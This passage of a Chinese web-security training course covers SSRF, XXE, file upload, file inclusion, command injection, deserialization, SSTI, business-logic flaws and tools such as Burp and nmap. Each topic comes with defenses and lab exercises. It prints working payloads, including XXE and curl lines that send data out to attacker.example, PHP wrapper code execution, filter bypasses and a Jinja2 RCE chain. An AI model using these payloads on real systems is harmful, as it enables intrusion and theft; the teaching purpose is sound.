+<ol><li><strong>白名单</strong>目标域名/协议,而不是黑名单 IP。</li><li>校验要放在<strong>解析之后</strong>:先 DNS 解析,再校验解析出的 IP 不属于内网段/元数据地址(防 rebinding 需固定解析结果)。</li><li>禁用 <code>file://</code>、<code>gopher://</code>、<code>ftp://</code> 等协议,只放 http(s)。</li><li>云主机启用 IMDSv2;业务服务器尽量最小化出网权限。</li></ol>
+<hr>
+<h3>二、XXE(XML External Entity Injection)</h3>
+<h4>2.1 XML 基础回顾</h4>
+<pre><code class="lang-xml">&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [                      &lt;!-- DTD:可定义实体 --&gt;
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;root&gt;&amp;xxe;&lt;/root&gt;                   &lt;!-- 引用实体 → 展开 SYSTEM 指向的内容 --&gt;</code></pre>
+<p><strong>外部实体</strong>让解析器去读一个 URI —— 这就是 SSRF/文件读取的入口。</p>
+<h4>2.2 哪里有 XML</h4>
+<ul><li>SOAP API、老接口(<code>&lt;soapenv&gt;</code> 包裹)</li><li>文件格式:docx/xlsx(本质是 zip+xml)、SVG 图片、RSS、Sitemap</li><li>配置上传、单点登录(SAML)</li></ul>
+<p><strong>发现</strong>:请求体/上传文件里出现 <code>&lt;?xml</code> 或接口 Content-Type 为 <code>text/xml</code>。</p>
+<h4>2.3 有回显利用:读文件</h4>
+<pre><code class="lang-xml">&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE r [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;r&gt;&amp;xxe;&lt;/r&gt;</code></pre>
+<p>读不了多行内容时的技巧:通过 <code>php://filter</code>、或让文件内容包进 CDATA 结构变通。</p>
+<h4>2.4 无回显(OOB/盲XXE):外带数据</h4>
+<p>本地攻击者服务器放一个 DTD:</p>
+<pre><code class="lang-xml">&lt;!ENTITY % file SYSTEM "file:///etc/hostname"&gt;
+&lt;!ENTITY % eval "&lt;!ENTITY &amp;#x25; send SYSTEM 'http://attacker.example/?d=%file;'&gt;"&gt;
+%eval;
+%send;</code></pre>
+<p>提交的 XML 引用该外部 DTD → 目标服务器主动把文件内容拼进 URL 请求攻击者服务器。<strong>FTP 协议外带</strong>可解决含换行内容的问题。</p>
+<h4>2.5 其他危害形态</h4>
+<div class="tbl"><table><thead><tr><th>形态</th><th>说明</th></tr></thead><tbody><tr><td>SSRF</td><td><code>SYSTEM "http://169.254.169.254/"</code> 同 SSRF 手法</td></tr><tr><td>DoS(Billion Laughs)</td><td>实体指数展开撑爆内存</td></tr><tr><td>XInclude</td><td>输入被嵌入已存在的 XML 文档中间时,用 <code>&lt;xi:include&gt;</code> 注入</td></tr><tr><td>文件上传变体</td><td>上传含恶意 DTD 的 SVG / docx,由后端解析触发</td></tr></tbody></table></div>
+<h4>2.6 防御</h4>
+<div class="tbl"><table><thead><tr><th>语言/库</th><th>措施</th></tr></thead><tbody><tr><td>Python <code>defusedxml</code></td><td>默认禁外部实体</td></tr><tr><td>Java</td><td><code>factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)</code></td></tr><tr><td>PHP</td><td><code>libxml_disable_entity_loader(true)</code>(旧版本)</td></tr><tr><td>通用</td><td>禁用 DTD 与外部实体;改用 JSON</td></tr></tbody></table></div>
+<hr>
+<h3>动手实验</h3>
+<ol><li><strong>PortSwigger SSRF labs 必做</strong>:Basic SSRF against the local server、Basic SSRF against another back-end system、SSRF with blacklist-based input filter、SSRF with filter bypass via an open redirection vulnerability。</li><li><strong>PortSwigger XXE labs 必做</strong>:Exploiting XXE using external entities to retrieve files、Blind XXE with out-of-band interaction、Exploiting XInclude、Exploiting XXE via image file upload。</li><li><strong>本地搭建练习</strong>:Flask 写一个接收 URL 参数并用 requests 抓取的"预览"功能,用 file:// 打通,再实现白名单防御。</li><li>在 DVWA 中体会:哪类功能最像 SSRF 漏洞点?</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能列出 3 种以上 SSRF 产生场景</span></li><li class="chk"><input type="checkbox"><span>能解释云元数据攻击为什么是最危险的 SSRF 形态</span></li><li class="chk"><input type="checkbox"><span>能写出有回显 XXE 读文件的 payload 并解释 DTD 语法</span></li><li class="chk"><input type="checkbox"><span>能描述盲 XXE 外带数据的完整流程</span></li><li class="chk"><input type="checkbox"><span>能说出"解析后校验 IP"是防什么攻击</span></li></ul>
+</section>
+<section class="lesson" id="lesson-06">
+<h3>学习目标</h3>
+<ul><li>掌握文件上传的各层检测与对应绕过,理解 getshell 的本质</li><li>掌握 LFI/RFI 与 PHP 伪协议利用</li><li>掌握命令注入与无回显利用</li><li>三者共同点:<strong>用户数据最终被执行</strong></li></ul>
+<hr>
+<h3>一、文件上传漏洞</h3>
+<h4>1.1 本质与危害</h4>
+<p>上传功能若未严格校验 → 上传可执行脚本(webshell)→ 获得服务器控制权。<br><strong>getshell 只是证明手段;真实授权测试中拿到"可执行命令"的证据即停,不碰业务数据。</strong></p>
+<h4>1.2 检测点与绕过对照表(核心)</h4>
+<div class="tbl"><table><thead><tr><th>检测层</th><th>常见实现</th><th>绕过思路</th></tr></thead><tbody><tr><td>前端 JS 校验</td><td>检查扩展名后才提交</td><td>Burp 改包绕过(前端校验形同虚设)</td></tr><tr><td>Content-Type(MIME)</td><td>校验 <code>image/jpeg</code></td><td>抓包改 <code>Content-Type: image/jpeg</code>,内容不变</td></tr><tr><td>后缀黑白名单</td><td>禁 <code>php/asp/jsp</code></td><td><code>php3/php4/php5/phtml/phar</code>、<code>.Php</code>(大小写)、<code>shell.php .</code>(尾部空格/点,Windows)、双写 <code>shell.pphphp</code>(替换过滤后剩 <code>php</code>)</td></tr><tr><td>文件头(magic)</td><td>检测 <code>GIF89a</code> 等</td><td>图片马:文件头写 <code>GIF89a</code> + PHP 代码;或真图片+附加代码</td></tr><tr><td>二次渲染</td><td>GD 库重绘图片</td><td>找渲染后不变的区块插入代码(PHP 需深入分析)</td></tr><tr><td>路径/文件名</td><td>可控保存路径</td><td><code>%00</code> 截断(旧 PHP &lt;5.3.4)、<code>/.</code> 变换</td></tr><tr><td>解析漏洞</td><td>服务器配置缺陷</td><td>Nginx <code>x.jpg/xxx.php</code>、IIS 6 <code>x.asp;.jpg</code>、Apache 多后缀(按配置)</td></tr></tbody></table></div>
+<p><strong>辅助武器</strong>(需服务器支持,靶场练习):</p>
+<ul><li><code>.htaccess</code>(Apache):上传它让 <code>.jpg</code> 按 PHP 解析</li><li><code>.user.ini</code>(PHP):指定每个请求前自动 include 某文件</li><li><strong>条件竞争</strong>:先上传-后校验删除的时间窗内疯狂访问(用 Burp Intruder 高并发两组请求)</li></ul>
+<h4>1.3 防御</h4>
+<ol><li>服务端<strong>白名单</strong>后缀 + 校验文件头 + MIME。</li><li>文件名随机化重命名,路径不可控。</li><li><strong>存储与执行分离</strong>:上传目录禁执行(Nginx/Apache 配置),或直接存对象存储(如 OSS/S3)通过 CDN 提供。</li><li>图片类用二次渲染或重编码。</li><li>记录与告警。</li></ol>
+<hr>
+<h3>二、文件包含(LFI / RFI)</h3>
+<h4>2.1 原理</h4>
+<pre><code class="lang-php">include($_GET['page']);   // 用户可控的 include/require</code></pre>
+<pre><code class="lang-txt">?page=../../../../etc/passwd          # 目录穿越读任意文件
+?page=../../logs/access.log          # 包含日志</code></pre>
+<h4>2.2 PHP 伪协议(核心武器)</h4>
+<pre><code class="lang-txt">?page=php://filter/read=convert.base64-encode/resource=index.php
+# 读源码(Base64 输出)—— 代码审计入口,极常用
+
+?page=data://text/plain,&lt;?php system('id');?&gt;
+# data 协议直接执行(allow_url_include 开启时)
+
+?page=php://input  + POST: &lt;?php system('id');?&gt;</code></pre>
+<h4>2.3 包含 getshell 的思路链</h4>
+<div class="tbl"><table><thead><tr><th>载体</th><th>做法</th></tr></thead><tbody><tr><td>上传的图片马</td><td>包含 <code>shell.jpg</code> → 代码执行</td></tr><tr><td>日志文件</td><td>UA 里塞 PHP 代码,包含 access.log</td></tr><tr><td>Session 文件</td><td>把代码写进 session 变量,包含 session 文件</td></tr><tr><td>/proc 相关(Linux)</td><td>环境变量注入 + 包含 <code>/proc/self/environ</code>(旧内核)</td></tr></tbody></table></div>
+<h4>2.4 防御</h4>
+<ul><li>白名单允许包含的文件列表(如 <code>?page=home</code> → 固定映射 <code>pages/home.php</code>)</li><li><code>open_basedir</code> 限制可访问目录</li><li>关闭 <code>allow_url_include</code>(防 RFI)</li><li>用户输入不直接进 include 参数</li></ul>
+<hr>
+<h3>三、命令注入(RCE)</h3>
+<h4>3.1 原理</h4>
+<pre><code class="lang-php">system("ping -c 2 " . $_GET['ip']);</code></pre>
+<p>输入 <code>127.0.0.1; cat /etc/passwd</code> → 拼接后两条命令都执行。</p>
+<h4>3.2 常用连接符</h4>
+<pre><code class="lang-txt">;        顺序执行
+&amp;&amp;       前成功则执行
+||       前失败则执行
+|        管道
+$(cmd)   命令替换
+`cmd`    反引号命令替换
+%0a      换行(多行命令)</code></pre>
+<h4>3.3 过滤绕过(学习向)</h4>
+<div class="tbl"><table><thead><tr><th>过滤</th><th>绕过</th></tr></thead><tbody><tr><td>空格过滤</td><td><code>${IFS}</code>、<code>$IFS$9</code>、<code>&lt;</code>、<code>{cat,/etc/passwd}</code></td></tr><tr><td>关键字过滤(cat)</td><td><code>ca\t</code>、<code>more</code>、<code>less</code>、<code>head</code>、<code>tac</code>、<code>nl</code></td></tr><tr><td>通配符</td><td><code>/???/??t /??c/p??sw??</code> 配合 <code>?</code>、<code>*</code></td></tr></tbody></table></div>
+<h4>3.4 无回显利用(Blind RCE)</h4>
+<p>页面上看不到输出时:</p>
+<ol><li><strong>时间</strong>:<code>; sleep 5</code> 观察延迟。</li><li><strong>DNS/HTTP 外带</strong>:<code>; curl http://attacker.example/$(cat flag|base64)</code>(学习环境自建接收端,如 <code>dnslog</code> 类工具或本地 http server)。</li><li><strong>写入 Web 目录</strong>再访问读取。</li></ol>
+<h4>3.5 防御</h4>
+<ol><li><strong>不调用系统命令</strong>(根本解法:用语言内置库,如 ping 用 socket 实现不了就用库函数)。</li><li>必须调用时:<code>escapeshellarg()</code> 包裹参数 + 白名单校验 + 最小权限运行。</li></ol>
+<hr>
+<h3>动手实验</h3>
+<ol><li><strong>upload-labs 全通关</strong>(Docker:<code>docker run -d -p 80:80 cuer/upload-labs</code>):20 关覆盖上表所有绕过技术,每关先想绕法再看提示。</li><li><strong>DVWA</strong>:</li></ol>
+<ul><li>File Upload:low→high;结合 File Inclusion 打出图片马 getshell(体验组合漏洞)。</li><li>File Inclusion:low 关用 <code>php://filter</code> 读出 DVWA 源码。</li><li>Command Injection:low→high,high 关用 <code>|</code> 后接命令的技巧绕过黑名单。</li></ul>
+<ol><li><strong>PortSwigger labs</strong>:OS command injection 系列(含 blind with time delays、with output redirection)。</li><li>条件竞争:对 upload-labs 某关用 Intruder 高并发体验"上传-删除"竞争。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能画出文件上传"检测层-绕过"对照表(默写)</span></li><li class="chk"><input type="checkbox"><span>能用 php://filter 读出任意靶场页面源码</span></li><li class="chk"><input type="checkbox"><span>能写出包含日志 getshell 的完整步骤</span></li><li class="chk"><input type="checkbox"><span>能列出 6 种命令连接符并说出区别</span></li><li class="chk"><input type="checkbox"><span>能说出"存储与执行分离"为什么是上传防御的关键</span></li></ul>
+</section>
+<section class="lesson" id="lesson-07">
+<h3>学习目标</h3>
+<ul><li>理解"不可信数据在反序列化时被当作代码逻辑执行"这一模型</li><li>了解 PHP / Java / Python 三大生态的反序列化利用模式</li><li>掌握 SSTI 的探测、利用与区分模板引擎</li></ul>
+<blockquote>本章偏原理与利用链思维,是理解中高危 RCE 漏洞(大量历史 CVE)的基础。学习材料以靶场复现为主。</blockquote>
+<hr>
+<h3>一、反序列化漏洞总览</h3>
+<h4>1.1 模型</h4>
+<pre><code class="lang-txt">序列化:对象 → 字节流/字符串(存储、传输)
+反序列化:字节流 → 对象(恢复)
+
+危险点:反序列化过程会自动调用"魔术方法/回调",
+       用户可控的字节流决定了对象结构与属性值
+       → 攻击者构造对象链,让魔术方法串联执行到危险函数(POP链/RCE)</code></pre>
+<p><strong>一图记忆</strong>:注入类漏洞 = 数据变语法;反序列化 = 数据变对象,对象生命周期自动触发代码。</p>
+<h4>1.2 PHP</h4>
+<pre><code class="lang-php">// 漏洞代码模式
+unserialize($_COOKIE['data']);
+
+// 攻击者控制的序列化串决定对象
+O:8:"Example":1:{s:4:"test";s:8:"phpinfo();}</code></pre>
+<p>关键概念:</p>
+<ul><li><strong>魔术方法</strong>:<code>__wakeup</code>、<code>__destruct</code>、<code>__toString</code>、<code>__call</code> —— 序列化/反序列化/类型转换时自动调用。</li><li><strong>POP 链</strong>:在项目代码里找到"魔术方法 → 危险函数(sink)"的调用链,构造属性值让链成立。</li><li><strong>phar 反序列化</strong>:即使代码没有 <code>unserialize()</code>,<code>file_exists()</code> 等 phar 流包装器操作也会触发 phar 元数据反序列化(需文件操作点)。</li></ul>
+<p>学习路径:sqli-labs 作者的另一套 <strong>PHP 反序列化靶场</strong>、ctf-wiki 反序列化章节。</p>
+<h4>1.3 Java(生产环境危害最大)</h4>
+<pre><code class="lang-txt">ObjectInputStream.readObject(用户输入)
+→ 依赖库(gadget chain)里存在可串联的调用链
+→ Runtime.exec / 远程类加载</code></pre>
+<ul><li><strong>Gadget 链</strong>:来自常见依赖,如 Apache Commons Collections(经典的 CC 链)、CommonsBeanutils。</li><li><strong>ysoserial</strong>:生成利用链 payload 的学习/红队工具(仅用于授权环境)。</li><li>常见入口:</li><li>Web 中间件反序列化端口(JBoss/WebLogic/WebSphere 老版本)</li><li><strong>Shiro-550</strong>:RememberMe Cookie 用硬编码 AES key 加密序列化对象 → 通用漏洞编号 CVE-2016-4437,Vulhub 可复现</li><li>RMI/JNDI:反序列化/引用远端对象 → 结合 LDAP/RMI 加载恶意类(JNDI 注入,log4shell 的原理近亲)</li></ul>
+<p><strong>log4shell(CVE-2021-44228)顺带理解</strong>:JNDI lookup <code>${jndi:ldap://attacker/a}</code> 被日志库解析 → 连接攻击者 LDAP → 加载执行类。与反序列化同属"数据被当作可执行引用"家族。</p>
+<h4>1.4 Python</h4>
+<pre><code class="lang-python">import pickle
+pickle.loads(不可信数据)   # __reduce__ 可定义反序列化时执行任意表达式</code></pre>
+<p>规则:<strong>永远不要 pickle 不可信数据</strong>。Web 场景常见于 Flask session(Cookie 直接存 pickle,历史版本/自研框架)、缓存(Redis 里存 pickle)、任务队列(芹菜 Celery 老配置)。</p>
+<h4>1.5 防御</h4>
+<div class="tbl"><table><thead><tr><th>措施</th><th>说明</th></tr></thead><tbody><tr><td>不反序列化不可信数据(根治)</td><td>改 JSON(只恢复数据,不恢复对象行为)</td></tr><tr><td>白名单反序列化</td><td>Java:<code>ObjectInputFilter</code>;Python:限制可加载类</td></tr><tr><td>升级依赖/中间件</td><td>消除已知 gadget 链</td></tr><tr><td>完整性与签名(Shiro 等场景)</td><td>硬编码 key 是伪安全</td></tr></tbody></table></div>
+<hr>
+<h3>二、SSTI(服务端模板注入)</h3>
+<h4>2.1 原理</h4>
+<pre><code class="lang-python"># 错误用法:用户输入拼进了"模板字符串"
+render_template_string("Hello " + name)</code></pre>
+<p>输入 <code>{{7*7}}</code> 页面显示 <code>Hello 49</code> → 模板引擎把输入当代码执行了。<br>(对比安全用法:<code>render_template_string("Hello {{name}}", name=name)</code>,数据只是变量。)</p>
+<h4>2.2 探测与引擎区分</h4>
+<pre><code class="lang-txt">{{7*7}}      → 49       → Jinja2 / Twig 一类
+${7*7}       → 49       → Freemarker / Velocity / EL
+&lt;%= 7*7 %&gt;   → 49       → ERB / EJS
+#{7*7}       → 49       → Ruby / Thymeleaf 变体</code></pre>
+<h4>2.3 Jinja2 利用链(学习向,本地环境)</h4>
+<pre><code class="lang-jinja">{{ ''.__class__.__mro__[1].__subclasses__() }}
+# 沿着 对象→类→基类→子类 的链找到 os._wrap_close 等含 Popen 的类
+# 再调用其 popen 执行命令</code></pre>
+<p>这条链的意义:<strong>理解 Python 对象模型可以导航到危险函数</strong>,而不是背 payload。学会以后,其他引擎(Twig、Velocity)的同构链自己能推。</p>
+<p>低危起步:先演示读配置 <code>{{ config }}</code>(Flask)→ 泄漏 SECRET_KEY,再升级到 RCE。</p>
+<h4>2.4 常见引擎对照</h4>
+<div class="tbl"><table><thead><tr><th>引擎</th><th>框架</th><th>危险点</th></tr></thead><tbody><tr><td>Jinja2</td><td>Flask</td><td>Python 对象链</td></tr><tr><td>Twig</td><td>PHP Symfony</td><td><code>_self</code>、过滤器链</td></tr><tr><td>Velocity / Freemarker</td><td>Java</td><td>类加载、反射</td></tr><tr><td>Thymeleaf</td><td>Spring</td><td>表达式预处理</td></tr><tr><td>ERB</td><td>Ruby</td><td><code>&lt;%= %&gt;</code> 直接执行 Ruby</td></tr></tbody></table></div>
+<h4>2.5 防御</h4>
+<ul><li>用户输入<strong>永远作为变量传入</strong>,不拼接进模板字符串。</li><li>沙箱环境(Jinja2 SandboxedEnvironment)+ 禁危险属性。</li><li>最小化模板引擎能力(不暴露 config/对象模型)。</li></ul>
+<hr>
+<h3>三、学习路径:用 Vulhub 复现</h3>
+<p>Vulhub(github.com/vulhub/vulhub)一键起环境,每个 README 都有原理讲解:</p>
+<pre><code class="lang-bash">git clone https://github.com/vulhub/vulhub.git
+cd vulhub/shiro/CVE-2016-4428   # 目录名以仓库实际为准(如 shiro/CVE-2016-4437)
+docker compose up -d
+# 按仓库 README 复现,记笔记:漏洞原理 → 触发条件 → 利用步骤 → 修复方式</code></pre>
+<p>推荐复现清单(挑 4~6 个):</p>
+<ol><li>Shiro-550(Java 反序列化 + 硬编码密钥)</li><li>Fastjson/Jackson 反序列化(.json 数据变对象)</li><li>Struts2 S2-045(内容类型表达式)</li><li>Log4j2 log4shell(JNDI)</li><li>Python Flask SSTI(自建小 demo)</li><li>PHP unserialize 类靶场一例</li></ol>
+<blockquote>每复现完一个,写"漏洞档案":CVE 编号 / 影响版本 / 原理一句话 / 关键 payload / 官方修复方式。积累下去就是你的漏洞库。</blockquote>
+<hr>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能向别人解释"反序列化漏洞中数据如何变成执行的代码"</span></li><li class="chk"><input type="checkbox"><span>能说出 PHP 魔术方法与 POP 链的关系</span></li><li class="chk"><input type="checkbox"><span>能解释 Java gadget chain 为什么依赖第三方库</span></li><li class="chk"><input type="checkbox"><span>能用 <code>{{7*7}}</code> 类探测区分至少 3 种模板引擎</span></li><li class="chk"><input type="checkbox"><span>能说出 SSTI 的正确编码方式(变量 vs 拼接)</span></li><li class="chk"><input type="checkbox"><span>完成 ≥2 个 Vulhub 环境复现并写出漏洞档案</span></li></ul>
+</section>
+<section class="lesson" id="lesson-08">
+<h3>学习目标</h3>
+<ul><li>掌握水平/垂直越权(IDOR)的测试方法</li><li>掌握支付、认证、验证码等业务逻辑的测试思路</li><li>建立"手工测试 checklist"体系 —— 扫描器测不出的洞,靠方法论挖</li></ul>
+<hr>
+<h3>一、为什么逻辑漏洞最重要</h3>
+<ul><li><strong>扫描器扫不出来</strong>:没有特征 payload,只有"合理的请求做了不合理的事"。</li><li><strong>赏金命中率最高</strong>:HackerOne 等平台公开报告里,越权/逻辑类常年占据主流。</li><li><strong>考验的是脑子</strong>:理解业务,才能发现"这个流程哪里能被滥用"。</li></ul>
+<hr>
+<h3>二、越权(Broken Access Control)</h3>
+<h4>2.1 水平越权(IDOR,Insecure Direct Object Reference)</h4>
+<p><strong>本质:改了资源 ID,服务端没校验"这个资源属于当前登录用户"。</strong></p>
+<pre><code class="lang-txt">GET /api/order/10001   ← 我的订单
+GET /api/order/10002   ← 改成别人的,若返回数据 → 水平越权</code></pre>
+<p>ID 形态与应对:</p>
+<div class="tbl"><table><thead><tr><th>ID 形态</th><th>测试思路</th></tr></thead><tbody><tr><td>顺序数字</td><td>+1/-1 遍历</td></tr><tr><td>哈希/UUID</td><td>从其他接口/页面泄漏处收集他人 ID;查遍历泄漏</td></tr><tr><td>手机号/邮箱作参数</td><td>换成自己的第二账号,再换成探测值</td></tr><tr><td>加密 ID</td><td>可解密则改内容重加密;不可解密找其他参数</td></tr></tbody></table></div>
+<p><strong>双账号法(标准测试法)</strong>:</p>
+<ol><li>注册账号 A、账号 B。</li><li>用 A 登录,把请求里 A 的资源 ID 换成 B 的。</li><li>若能读/写 B 的资源 → 漏洞成立,截图证据(注意脱敏)。</li></ol>
+<h4>2.2 垂直越权(未授权访问/提权)</h4>
+<ul><li>普通用户直接访问管理员接口:<code>GET /admin/users</code>(拿 B 普通账号的 Cookie 请求 admin 路径)。</li><li>仅前端隐藏管理入口,后端不校验角色 → 改角色参数、直接访问功能接口。</li><li>常见暴露点:<code>/swagger</code>、<code>/api-docs</code>、<code>/actuator/*</code>、<code>/druid</code>、<code>/.git</code>、调试接口。</li></ul>
+<h4>2.3 参数级的信任翻转</h4>
+<p>服务端信任了客户端传来的角色/价格/用户 ID:</p>
+<pre><code class="lang-txt">POST /api/profile   {"uid": 12345, "role": "vip", "price": 0}
+                    ↑ uid、role、price 都不该由客户端提交</code></pre>
+<p><strong>技巧</strong>:把响应里看到的所有字段尝试塞进请求体(参数污染/批量赋值,Mass Assignment)。</p>
+<hr>
+<h3>三、支付与业务逻辑</h3>
+<div class="tbl"><table><thead><tr><th>测试点</th><th>思路</th></tr></thead><tbody><tr><td>金额篡改</td><td>订单金额从 100 改 0.01、改负数(负数可能反而增加余额)</td></tr><tr><td>数量篡改</td><td>数量改 0、-1、超大数、小数</td></tr><tr><td>商品替换</td><td>A 商品价格 + B 商品 ID 混搭提交</td></tr><tr><td>优惠券</td><td>重复使用、叠加使用、与其他账号共用</td></tr><tr><td>重放</td><td>同一支付请求重放(竞态:余额只扣一次,奖励发两次)</td></tr><tr><td>流程跳跃</td><td>跳过中间步骤(未支付直接调"已支付回调"接口)</td></tr><tr><td>汇率/币种</td><td>用低价币种标价,用高价币种结算</td></tr></tbody></table></div>
+<blockquote>仅在靶场/授权测试中练习;真实业务中发现此类漏洞,报告并停手。</blockquote>
+<hr>
+<h3>四、认证与账号逻辑</h3>
+<h4>4.1 验证码绕过</h4>
+<div class="tbl"><table><thead><tr><th>缺陷</th><th>测试法</th></tr></thead><tbody><tr><td>前端校验</td><td>删掉验证码参数直接重放</td></tr><tr><td>不一次性</td><td>同一验证码反复用</td></tr><tr><td>通用/后门码</td><td>了解常见测试习惯(如 000000)仅作参考</td></tr><tr><td>无频率限制</td><td>爆破 4 位数字验证码</td></tr><tr><td>响应泄漏</td><td>响应体/头里直接带了验证码</td></tr><tr><td>可跳过</td><td>"忘记验证码"流程直达下一步</td></tr></tbody></table></div>
+<h4>4.2 密码重置(高频漏洞区)</h4>
+<p>把重置流程 6 步(填账号→收码→验码→设新密码)逐步"越走":</p>
+<ul><li>验证码验证通过后,改请求里的账号参数 → 给别人重置。</li><li>token 可预测(时间戳、用户名 MD5)。</li><li>响应里泄漏 token/验证码。</li><li>第一步传自己账号,第二步传别人账号,看绑定关系在哪一步确立。</li><li>重置链接 Host 头注入(<code>Host: attacker.example</code> → 链接发到攻击域)。</li></ul>
+<h4>4.3 登录相关</h4>
+<ul><li>用户名枚举:登录失败提示"用户不存在" vs "密码错误"的差异(响应/耗时)。</li><li>无锁定/无验证码 → 密码爆破(Burp Intruder,仅靶场)。</li><li>旧 token 不失效:改密码后旧会话仍有效。</li></ul>
+<hr>
+<h3>五、竞态条件(Race Condition)</h3>
+<p><strong>原理</strong>:关键操作"检查-执行"不原子。并发 N 个请求同时通过"余额够"检查 → 余额用 N 次或奖励领 N 份。</p>
+<pre><code class="lang-txt">经典场景:签到领奖、优惠券领取、提现、投票
+工具:Burp Turbo Intruder / Intruder 并发 30 连发(同帧发送)</code></pre>
+<p><strong>测试要点</strong>:两组请求组(领奖 + 查询),选"单次限额"型业务最容易命中。</p>
+<hr>
+<h3>六、逻辑漏洞通用测试 Checklist</h3>
+<p>每个新目标都过一遍:</p>
+<pre><code class="lang-txt">□ 所有 API:带 A 账号 Cookie,把参数里的对象 ID 全换成 B 账号的
+□ 所有 POST:删掉非必需字段、加服务端不该收的字段(uid/role/isAdmin/price)
+□ 关键流程:逐步重放/跳步,确认每一步服务端都验证了前置条件
+□ 唯一性资源(token/验证码/订单号):可预测吗?可重放吗?过期吗?
+□ 数值型输入:0、负数、超大数、小数、字符串、超长、Unicode
+□ 两个账号并发:登录态、验证码、优惠券、签到在双端的表现
+□ 前端有但后端没有的功能(注释掉的按钮、隐藏的路由)</code></pre>
+<hr>
+<h3>动手实验</h3>
+<ol><li><strong>PortSwigger</strong>:Business logic vulnerabilities 全系列 labs(全部必做,这是逻辑漏洞最好的免费教材);Authentication 系列 labs。</li><li><strong>自建靶场</strong>:用 Flask 写一个带 <code>/api/order/&lt;id&gt;</code> 的小站,不校验属主 → 用双账号法打穿,再修复重测。</li><li><strong>DVWA</strong> 弱会话、CSRF 关联练习:体会"信任了客户端"的各种形态。</li><li>竞态:自建一个"领优惠券"接口(检查余额+扣减),用 Turbo Intruder 并发打出重复领取。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能说出水平与垂直越权的区别及各自测试法</span></li><li class="chk"><input type="checkbox"><span>能完整执行"双账号法"并留下规范证据</span></li><li class="chk"><input type="checkbox"><span>能列出密码重置流程的 4 种以上漏洞形态</span></li><li class="chk"><input type="checkbox"><span>能解释竞态条件的成因与检测工具</span></li><li class="chk"><input type="checkbox"><span>能默写逻辑漏洞通用 checklist 至少 5 条</span></li></ul>
+</section>
+<section class="lesson" id="lesson-09">
+<h3>学习目标</h3>
+<ul><li>精通 Burp Suite(漏洞挖掘 80% 的时间在它里面)</li><li>掌握 Nmap / nuclei / ffuf / sqlmap 的常用姿势</li><li>理解自动化与手工的分工边界</li></ul>
+<hr>
+<h3>一、Burp Suite(核心,必须精通)</h3>
+<h4>1.1 模块地图</h4>
+<div class="tbl"><table><thead><tr><th>模块</th><th>用途</th><th>使用频率</th></tr></thead><tbody><tr><td><strong>Proxy</strong></td><td>拦截浏览器流量</td><td>★★★★★(呼吸一样)</td></tr><tr><td><strong>Target/Site map</strong></td><td>站点地图、Scope 控制</td><td>★★★★</td></tr><tr><td><strong>Repeater</strong></td><td>手工改包重放(主战场)</td><td>★★★★★</td></tr><tr><td><strong>Intruder</strong></td><td>批量.fuzz/爆破(4 种模式)</td><td>★★★★</td></tr><tr><td><strong>Decoder/Comparer</strong></td><td>编码转换、响应对比</td><td>★★★</td></tr><tr><td><strong>Extensions</strong></td><td>插件生态</td><td>★★★★</td></tr></tbody></table></div>
+<h4>1.2 Intruder 四种攻击模式(必须分清)</h4>
+<div class="tbl"><table><thead><tr><th>模式</th><th>行为</th><th>适用</th></tr></thead><tbody><tr><td>Sniper</td><td>一个 payload 位,逐个替换</td><td>单参数 fuzz</td></tr><tr><td>Battering ram</td><td>同一 payload 塞所有位</td><td>用户名=密码爆破</td></tr><tr><td>Pitchfork</td><td>多组字典平行对应</td><td>用户名+密码成对</td></tr><tr><td>Cluster bomb</td><td>多组字典全组合</td><td>用户名×密码全试</td></tr></tbody></table></div>
+<h4>1.3 必装插件(BApp Store / 本地)</h4>
+<div class="tbl"><table><thead><tr><th>插件</th><th>作用</th></tr></thead><tbody><tr><td><strong>Autorize</strong></td><td>自动检测越权:用 A 的请求 + B 的 Cookie 重放,对比响应</td></tr><tr><td><strong>Param Miner</strong></td><td>挖隐藏参数、隐藏请求头</td></tr><tr><td><strong>Turbo Intruder</strong></td><td>高并发(竞态条件必备)</td></tr><tr><td><strong>HaE</strong></td><td>请求/响应高亮敏感信息(key、token、身份证号)</td></tr><tr><td>Active Scan++</td><td>增强主动扫描</td></tr></tbody></table></div>
+<h4>1.4 高频操作速成</h4>
+<pre><code class="lang-txt">1. 抓包:Proxy → Intercept on → 浏览器操作 → 右键 Send to Repeater
+2. Repeater:改参数 → Send → 看响应(改一次发一次,最快的学习循环)
+3. 标记:右键 → Add to scope;把无关域名过滤掉
+4. 转义分析:选中内容 → 右键 Decoder
+5. 响应对比:Comparer 里 diff 两个响应(越权测试常用)</code></pre>
+<h4>1.5 HTTPS 抓包配置(一次性)</h4>
+<ol><li>Proxy → Options → 确认监听 <code>127.0.0.1:8080</code>。</li><li>浏览器(FoxyProxy)指向 8080。</li><li>访问 <code>http://burp</code> 下载 CA 证书 → 导入浏览器并信任。</li><li>Firefox 独立代理设置比系统代理更可控,推荐。</li></ol>
+<hr>
+<h3>二、Nmap(资产发现)</h3>
+<pre><code class="lang-bash">nmap -sV -sC -p- -T4 target            # 全端口服务版+默认脚本
+nmap -Pn -p80,443 target.com/24        # 批量快扫
+nmap --script vuln target              # 危险性脚本,只对授权目标用</code></pre>
+<p>记住 3 件事:全端口很慢但值得、<code>-sV</code> 看版本、版本对漏洞库匹配。</p>
+<hr>
+<h3>三、nuclei(漏洞模板扫描)</h3>
+<pre><code class="lang-bash">nuclei -l urls.txt -severity critical,high -c 50</code></pre>
+<p>自定义模板(理解结构,以后能写自己的):</p>
+<pre><code class="lang-yaml">id: my-demo-detect
+info:
+  name: Demo Info Leak
+  severity: low
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/.env"
+    matchers:
+      - type: word
+        words:
+          - "DB_PASSWORD="</code></pre>
+<blockquote>定位:nuclei 是"已知漏洞指纹库"的批量验证器。<strong>它能告诉你有没有已知洞,不能告诉你未知洞</strong> —— 未知洞靠手工(前 8 课的方法)。</blockquote>
+<hr>
